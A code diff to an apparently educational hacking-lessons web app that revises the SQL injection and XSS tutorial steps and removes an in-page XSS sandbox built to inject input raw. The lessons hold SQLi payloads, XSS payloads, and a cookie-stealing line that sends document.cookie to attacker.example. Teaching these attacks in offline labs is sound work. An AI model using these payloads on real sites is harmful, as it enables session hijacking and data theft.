@@ -41,7 +41,6 @@ const ICONS = {
 const LI = {
   target:   `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="9"/><circle cx="12" cy="12" r="4"/><line x1="12" y1="1" x2="12" y2="5"/><line x1="12" y1="19" x2="12" y2="23"/><line x1="1" y1="12" x2="5" y2="12"/><line x1="19" y1="12" x2="23" y2="12"/></svg>`,
   terminal: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="4 17 10 11 4 5"/><line x1="12" y1="19" x2="20" y2="19"/></svg>`,
-  flask:    `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M9 3h6"/><path d="M10 3v6l-5 9a2 2 0 0 0 1.8 3h10.4a2 2 0 0 0 1.8-3l-5-9V3"/><line x1="7.5" y1="15" x2="16.5" y2="15"/></svg>`,
   shield:   `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>`,
   signal:   `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M5 12.5a9 9 0 0 1 14 0"/><path d="M8.5 15.5a4.5 4.5 0 0 1 7 0"/><circle cx="12" cy="18.5" r="1"/></svg>`,
 };
@@ -145,7 +144,7 @@ const MODULES = [
     { title: 'Extract Data with UNION SELECT', desc: 'Once you know the column count, append your own SELECT to pull data the application never meant to show you — here, usernames and password hashes from a users table.', code: { lang: 'text', text: "' UNION SELECT username, password FROM users-- " } },
     { title: 'Practise in the SQLi Practice Lab', desc: 'Scroll down to the <strong>SQLi Practice Lab</strong> below. It simulates <code>SELECT * FROM users WHERE email=&#39;?&#39; AND password=&#39;?&#39;</code> and shows you the exact generated query plus the server response for each payload you try, including a SQL syntax error for an unmatched quote and an "Unknown column" error if you push <code>ORDER BY</code> past the simulated column count. Click the quick-payload chips, or type your own.', code: null },
     { title: 'Common Mistakes', desc: '<strong>1)</strong> Forgetting the comment marker — without <code>-- </code> or <code>#</code>, the rest of the original query (like the password check) still runs and the tautology alone may not be enough.<br><br><strong>2)</strong> Assuming quotes are always needed — in a <strong>numeric</strong> context (an ID passed with no surrounding quotes in the original query), adding a stray <code>&#39;</code> usually just <strong>breaks the syntax</strong> instead of doing nothing; inject without a quote instead, e.g. <code>1 OR 1=1</code>. If the backend instead wraps values in <strong>double</strong> quotes, use <code>&quot;</code> as your breakout character, not <code>&#39;</code>.<br><br><strong>3)</strong> Wrong column count on UNION — a mismatched <code>UNION SELECT</code> throws a database error instead of data, so always confirm the count first with <code>ORDER BY</code>.<br><br><strong>4)</strong> Treating every error page as a confirmed vulnerability — a generic 500 error can also mean an unrelated bug, so look for a specific database error message (e.g. mentioning SQL syntax) before concluding the field is injectable.', code: null },
-    { title: 'Try It — Standalone SQLi Lab', desc: 'For a fuller walkthrough with a live SQL debug panel, open the standalone <strong>SQLi Lab</strong> from the Interactive Challenges list below ("Launch SQLi Lab"). It runs entirely offline inside the app — no setup required.', code: null },
+    { title: 'Try It — Standalone SQLi Labs', desc: 'For fuller walkthroughs with a live MySQL query log, open the two standalone labs from the Interactive Challenges list below: "Launch Login Bypass Lab" and "Launch UNION Extraction Lab". They run entirely offline inside the app — no setup required.', code: null },
     { title: 'Legal Use Only', desc: 'Only try these payloads against the built-in SQLi Practice Lab and standalone SQLi Lab, or against a database and application you own or are explicitly authorised to test. Submitting SQL injection payloads to a real site without permission is illegal.', code: null }
   ],
 
@@ -197,18 +196,18 @@ const MODULES = [
   analogy: { emoji: '\uD83C\uDFAD', text: 'Imagine putting up a poster on a community noticeboard. Normally, you just write text. But if the noticeboard doesn\'t restrict what you pin up, you could pin a magical set of instructions that hypnotize anyone who reads them. When a victim looks at the board, they unknowingly execute your instructions \u2014 perhaps handing over their wallet. XSS is injecting those magical instructions (JavaScript) into a webpage.' },
 
   steps: [
-    { title: 'What You Need', desc: 'Nothing to install. A browser with DevTools (<code>F12</code>) is enough to inspect how your input comes back; Kali ships Firefox (and Burp Suite, covered in a later module) preinstalled for the same job. Everything below is practised in the XSS Injection Sandbox further down this page — no target setup required.', code: null },
+    { title: 'What You Need', desc: 'Nothing to install. A browser with DevTools (<code>F12</code>) is enough to inspect how your input comes back; Kali ships Firefox (and Burp Suite, covered in a later module) preinstalled for the same job. Everything below is practised in the three XSS labs in the Interactive Challenges list — no target setup required.', code: null },
     { title: 'Spot the Vulnerable Pattern', desc: 'XSS exists whenever user input is written into a page\'s HTML without encoding. The vulnerable server-side code usually looks like simple string concatenation or template interpolation with no escaping function applied:', code: { lang: 'html', text: '<!-- Vulnerable template: renders the search term as raw HTML -->\n<p>Showing results for: ${searchTerm}</p>' } },
-    { title: 'Confirm Reflected XSS', desc: 'In the XSS Injection Sandbox below, type a harmless HTML tag — not a script — into the payload field and inject it. If it renders as real HTML instead of literal text, the page is not encoding your input.', code: { lang: 'html', text: '<h1>test</h1>' } },
-    { title: 'Read the Reflected Output', desc: 'Here is what the sandbox\'s page source looks like after injecting an <code>&lt;img&gt;</code> payload into the search box, annotated.<br><br>A properly encoded page would show the literal characters <code>&amp;lt;img ...&amp;gt;</code> as visible text — a harmless string with no HTML meaning.<br><br>Instead the raw <code>&lt;</code> and <code>&gt;</code> characters appear unescaped in the HTML, which means the browser parses them as a real <code>&lt;img&gt;</code> tag rather than as text — and once that tag exists, its <code>onerror</code> handler runs as script. A raw angle bracket where you expected text is the tell that output is not being encoded.', code: { lang: 'html', text: "<p>Showing results for: <img src=x onerror=alert('xss')></p>" } },
-    { title: 'Reflected XSS: Script Tag', desc: 'Now try the classic proof-of-concept payload. Inside the sandbox this triggers a JavaScript <code>alert()</code>, confirming arbitrary script execution in the page context.', code: { lang: 'html', text: '<script>alert(\'xss\')</script>' } },
+    { title: 'Confirm Reflected XSS', desc: 'In the Reflected XSS Lab, search for a harmless HTML tag — not a script. If it renders as real HTML instead of literal text, the page is not encoding your input.', code: { lang: 'html', text: '<h1>test</h1>' } },
+    { title: 'Read the Reflected Output', desc: 'Here is what a vulnerable search page\'s source looks like after injecting an <code>&lt;img&gt;</code> payload into the search box, annotated.<br><br>A properly encoded page would show the literal characters <code>&amp;lt;img ...&amp;gt;</code> as visible text — a harmless string with no HTML meaning.<br><br>Instead the raw <code>&lt;</code> and <code>&gt;</code> characters appear unescaped in the HTML, which means the browser parses them as a real <code>&lt;img&gt;</code> tag rather than as text — and once that tag exists, its <code>onerror</code> handler runs as script. A raw angle bracket where you expected text is the tell that output is not being encoded.', code: { lang: 'html', text: "<p>Showing results for: <img src=x onerror=alert('xss')></p>" } },
+    { title: 'Reflected XSS: Script Tag', desc: 'Now try the classic proof-of-concept payload. In the lab this triggers an <code>alert()</code> dialog, confirming arbitrary script execution in the page context.', code: { lang: 'html', text: '<script>alert(\'xss\')</script>' } },
     { title: 'Bypass a Script-Tag Filter', desc: 'Many naive filters only strip literal <code>&lt;script&gt;</code> tags. An <code>&lt;img&gt;</code> tag with a broken <code>src</code> fires its <code>onerror</code> handler instead — no <code>&lt;script&gt;</code> tag needed:', code: { lang: 'html', text: "<img src=x onerror=alert('xss')>" } },
-    { title: 'Stored XSS (Conceptually)', desc: 'Reflected XSS requires tricking one victim into clicking a crafted link. <strong>Stored XSS</strong> is worse: the payload is saved server-side (in a comment, profile field, or review) and fires automatically for every visitor — including an administrator — who later views that page. The sandbox simulates the reflected case; the payload behaves identically once a script actually executes.', code: null },
+    { title: 'Stored XSS', desc: 'Reflected XSS requires tricking one victim into clicking a crafted link. <strong>Stored XSS</strong> is worse: the payload is saved server-side (in a comment, profile field, or review) and fires automatically for every visitor — including an administrator — who later views that page. The Stored XSS Lab lets you post one to a comment section and watch it fire again for the next visitor.', code: null },
     { title: 'DOM-Based XSS', desc: '<strong>DOM-based XSS</strong> never touches the server at all — the entire data flow happens client-side in the browser. With a <code>#</code> URL fragment as the source, the part after <code>#</code> is never even sent to the server; client-side JavaScript reads it directly from <code>location.hash</code> and writes it into a dangerous sink. Note that <code>innerHTML</code> does <em>not</em> execute an injected <code>&lt;script&gt;</code> tag by itself — browsers block that specific case — so a real DOM-XSS payload against an <code>innerHTML</code> sink uses an event-handler vector like <code>&lt;img onerror&gt;</code> instead:', code: { lang: 'javascript', text: "// Vulnerable sink:\ndocument.getElementById('results').innerHTML = decodeURIComponent(location.hash.slice(1));\n\n// Triggered by visiting:\n// https://target.example/page#<img src=x onerror=alert('xss')>" } },
-    { title: 'What a Stolen Cookie Attack Looks Like', desc: 'The most common real-world XSS goal is session hijacking. An attacker-controlled script reads <code>document.cookie</code> and sends it to a server they control. This only works against cookies that are <em>not</em> flagged <code>HttpOnly</code> (see the defenses below) — in the sandbox below, this exact payload will not steal anything: the iframe has no <code>allow-same-origin</code>, so it runs with an opaque (null) origin, and reading <code>document.cookie</code> from an opaque origin throws a <code>SecurityError</code> instead of returning a value. There are no real cookies to read here:', code: { lang: 'html', text: '<script>fetch("https://attacker.example/steal?c=" + document.cookie)</script>' } },
-    { title: 'Try It — XSS Injection Sandbox', desc: 'Scroll down to the <strong>XSS Injection Sandbox</strong> below and inject each payload yourself, or click one of the quick-payload chips. The sandbox renders your payload inside a restricted iframe (<code>sandbox="allow-scripts allow-modals"</code>) — scripts execute and alerts show, so injection itself is real, but the iframe\'s opaque origin means there are no real cookies to read and nothing meaningful to steal.', code: null },
+    { title: 'What a Stolen Cookie Attack Looks Like', desc: 'The most common real-world XSS goal is session hijacking. An attacker-controlled script reads <code>document.cookie</code> and sends it to a server they control. This only works against cookies that are <em>not</em> flagged <code>HttpOnly</code> (see the defenses below). In the labs, <code>alert(document.cookie)</code> shows the cookie in a dialog instead; nothing is ever sent anywhere:', code: { lang: 'html', text: '<script>fetch("https://attacker.example/steal?c=" + document.cookie)</script>' } },
+    { title: 'Try It — XSS Labs', desc: 'Open the three labs from the Interactive Challenges list: <strong>Reflected</strong> (a news site\'s search page), <strong>Stored</strong> (recipe comments behind a script-tag filter) and <strong>DOM-based</strong> (a wishlist app that reads the URL fragment). Each has a DevTools panel that marks where your input lands in the HTML. They run offline and never execute payloads for real: dialogs are simulated.', code: null },
     { title: 'Common Mistakes', desc: '<strong>1)</strong> Confusing "my alert popped up" with "this is exploitable in production" — a proof-of-concept alert only proves script execution; a real impact still needs a realistic delivery path (a link a victim clicks, or a stored field an admin views).<br><br><strong>2)</strong> Assuming encoding on the server stops client-side DOM XSS — DOM-based XSS lives entirely in the browser\'s own JavaScript and is untouched by server-side output encoding.<br><br><strong>3)</strong> Testing only in the context you see — the same raw input might be safely encoded inside a <code>&lt;p&gt;</code> tag but dangerous inside an <code>onclick=""</code> attribute or a <code>&lt;script&gt;</code> block; always test every context separately.', code: null },
-    { title: 'Legal Use Only', desc: 'Only inject payloads into the XSS Injection Sandbox below, or into applications you own or are explicitly authorised to test. Injecting scripts into a real website or another person\'s session without permission is illegal.', code: null }
+    { title: 'Legal Use Only', desc: 'Only inject payloads into the built-in XSS labs, or into applications you own or are explicitly authorised to test. Injecting scripts into a real website or another person\'s session without permission is illegal.', code: null }
   ],
 
   defense: [
@@ -1121,96 +1120,6 @@ Ready. Type 'hydra' for usage help.</div>
           }
         });
       }
-    }, 100);
-  }
-
-  // ── XSS Sandbox Simulator ────────────────────────────────────────────────────
-  if (mod.id === 'xss') {
-    const xssHtml = `
-      <div class="section-card fade-in fade-in-delay-6" id="xssLabSection">
-        <div class="section-header">
-          <div class="section-icon concept">${LI.flask}</div>
-          <h3 class="section-title">XSS Injection Sandbox</h3>
-        </div>
-        <div class="section-body">
-          <p>A <strong>safe, isolated</strong> practice environment. Type an XSS payload below and click <strong>Inject</strong> to see it execute inside the simulated page. Fully offline.</p>
-          <div class="sim-stack sim-block">
-            <div class="sim-out">
-              <div class="sim-label">quick payloads</div>
-              <div class="sim-chips">
-                <button class="xss-payload-btn sim-chip" data-payload="&lt;script&gt;alert('XSS')&lt;/script&gt;">&lt;script&gt;alert()&lt;/script&gt;</button>
-                <button class="xss-payload-btn sim-chip" data-payload="&lt;img src=x onerror=alert('IMG XSS')&gt;">&lt;img onerror&gt;</button>
-                <button class="xss-payload-btn sim-chip" data-payload="&lt;svg onload=alert('SVG XSS')&gt;">&lt;svg onload&gt;</button>
-                <button class="xss-payload-btn sim-chip" data-payload="&lt;iframe src=javascript:alert('iframe XSS')&gt;">&lt;iframe src=js:&gt;</button>
-                <button class="xss-payload-btn sim-chip" data-payload="&lt;body onload=alert('Body XSS')&gt;">&lt;body onload&gt;</button>
-                <button class="xss-payload-btn sim-chip" data-payload="&lt;script&gt;document.body.style.background='red'&lt;/script&gt;">Defacement</button>
-              </div>
-            </div>
-            <div class="sim-row">
-              <input type="text" id="xssPayloadInput" class="sim-field" placeholder="Type or paste your XSS payload here..." autocomplete="off">
-              <button id="xssInjectBtn" class="btn btn-primary">Inject</button>
-              <button id="xssClearBtn" class="btn btn-secondary">Clear</button>
-            </div>
-            <div id="xssResult" class="sim-result" style="display:none;"></div>
-          </div>
-          <div class="sim-browser">
-            <div class="sim-panel-bar">
-              <div class="sim-dots"><span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span></div>
-              <span>vulnerable page — http://practice-site.local/search</span>
-            </div>
-            <iframe id="xssSandboxFrame" sandbox="allow-scripts allow-modals" srcdoc="&lt;html&gt;&lt;body style='font-family:Arial,sans-serif; padding:20px; background:#f8f8f8;'&gt;&lt;h3 style='color:#333;'&gt;🛍️ VulnShop — Product Search&lt;/h3&gt;&lt;div style='background:#fff; border:1px solid #ddd; padding:10px; border-radius:4px;'&gt;&lt;input type='text' placeholder='Search products...' style='width:80%;padding:6px;border:1px solid #ccc;border-radius:3px;'&gt; &lt;button style='padding:6px 14px;background:#e74c3c;color:#fff;border:none;border-radius:3px;cursor:pointer;'&gt;Search&lt;/button&gt;&lt;/div&gt;&lt;p style='color:#777;font-size:13px;margin-top:10px;'&gt;Showing results for: &lt;span id='search-result'&gt;(nothing yet)&lt;/span&gt;&lt;/p&gt;&lt;/body&gt;&lt;/html&gt;"></iframe>
-          </div>
-          <p class="sim-caption">Note: this sandbox uses a restricted iframe. Real payloads that steal cookies or make network requests won't work here (by design), but injection execution will be visible.</p>
-        </div>
-      </div>
-    `;
-    const challengesSection = document.getElementById('interactiveChallengesSection');
-    if (challengesSection) {
-      challengesSection.style.display = 'block';
-      challengesSection.insertAdjacentHTML('afterend', xssHtml);
-    } else {
-      document.getElementById('contentArea').insertAdjacentHTML('beforeend', xssHtml);
-    }
-    setTimeout(() => {
-      const payloadInput = document.getElementById('xssPayloadInput');
-      const injectBtn = document.getElementById('xssInjectBtn');
-      const clearBtn = document.getElementById('xssClearBtn');
-      const frame = document.getElementById('xssSandboxFrame');
-      const resultEl = document.getElementById('xssResult');
-
-      // Quick payload buttons
-      document.querySelectorAll('.xss-payload-btn').forEach(btn => {
-        btn.addEventListener('click', () => {
-          if (payloadInput) payloadInput.value = btn.dataset.payload;
-        });
-      });
-
-      function injectPayload() {
-        const raw = payloadInput ? payloadInput.value.trim() : '';
-        if (!raw) return;
-        // Build a fresh srcdoc each time so payload is always injected fresh
-        const safeSearchLabel = raw; // user-supplied, injected raw (that's the point!)
-        const newDoc = `<html><head><style>body{font-family:Arial,sans-serif;padding:20px;background:#f8f8f8;}h3{color:#333;}input{width:80%;padding:6px;border:1px solid #ccc;border-radius:3px;}button{padding:6px 14px;background:#e74c3c;color:#fff;border:none;border-radius:3px;cursor:pointer;}.result-box{background:#fff;border:1px solid #ddd;padding:10px;border-radius:4px;margin-top:10px;}</style></head><body><h3>🛍️ VulnShop — Product Search</h3><div style="background:#fff;border:1px solid #ddd;padding:10px;border-radius:4px;"><input type='text' value="${raw.replace(/"/g,'&quot;')}" style='width:80%;padding:6px;border:1px solid #ccc;border-radius:3px;'> <button style='padding:6px 14px;background:#e74c3c;color:#fff;border:none;border-radius:3px;'>Search</button></div><div class='result-box'><p style='color:#777;font-size:13px;'>Showing results for: ${safeSearchLabel}</p></div></body></html>`;
-        frame.srcdoc = newDoc;
-        // Check if it looks like an XSS payload
-        const isPayload = /<script|onerror|onload|javascript:|<svg|<iframe|<img/i.test(raw);
-        resultEl.style.display = 'block';
-        if (isPayload) {
-          resultEl.dataset.state = 'danger';
-          resultEl.innerHTML = '<strong>XSS Payload Detected!</strong> The application reflected your input without sanitization. In a real site, this would execute in every visitor\'s browser.';
-        } else {
-          resultEl.dataset.state = 'success';
-          resultEl.innerHTML = 'Input reflected but <strong>no script injection detected</strong>. Try adding HTML tags like <code>&lt;script&gt;</code> or <code>onerror</code>.';
-        }
-      }
-
-      if (injectBtn) injectBtn.addEventListener('click', injectPayload);
-      if (payloadInput) payloadInput.addEventListener('keydown', e => { if (e.key === 'Enter') injectPayload(); });
-      if (clearBtn) clearBtn.addEventListener('click', () => {
-        if (payloadInput) payloadInput.value = '';
-        resultEl.style.display = 'none';
-        frame.srcdoc = "<html><body style='font-family:Arial,sans-serif;padding:20px;background:#f8f8f8;'><h3 style='color:#333;'>🛍️ VulnShop — Product Search</h3><div style='background:#fff;border:1px solid #ddd;padding:10px;border-radius:4px;'><input type='text' placeholder='Search products...' style='width:80%;padding:6px;border:1px solid #ccc;border-radius:3px;'> <button style='padding:6px 14px;background:#e74c3c;color:#fff;border:none;border-radius:3px;cursor:pointer;'>Search</button></div><p style='color:#777;font-size:13px;margin-top:10px;'>Showing results for: <span id='search-result'>(nothing yet)</span></p></body></html>";
-      });
     }, 100);
   }
 
